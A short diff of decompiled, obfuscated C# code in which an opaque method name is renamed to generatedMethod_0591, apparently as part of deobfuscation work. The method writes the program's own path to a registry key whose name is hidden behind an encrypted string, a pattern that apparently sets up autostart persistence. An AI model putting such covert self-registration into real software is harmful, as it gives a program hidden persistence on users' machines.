@@ -60,7 +60,7 @@ public class clsRegistry
 		return true;
 	}
 
-	private static void P6BWYt7qdr()
+	private static void generatedMethod_0591()
 	{
 		RegistryKey registryKey = Registry.CurrentUser.OpenSubKey(LetBIuqOruLeKeHSpX0.MWUqsW1pSe(24316), writable: true);
 		registryKey.SetValue(clsSYS_VAR.SYS_REG_Soft_Name, Assembly.GetEntryAssembly().Location);
@@ -107,12 +107,12 @@ public class clsRegistry
 		string left = qAKWkelTQE();
 		if (Operators.CompareString(left, "", TextCompare: false) == 0)
 		{
-			P6BWYt7qdr();
+			generatedMethod_0591();
 		}
 		else if ((Operators.CompareString(left, Assembly.GetEntryAssembly().Location, TextCompare: false) != 0) & is_CreateNew_EventIfExist)
 		{
 			laUWnxwNE3();
-			P6BWYt7qdr();
+			generatedMethod_0591();
 		}
 	}
 
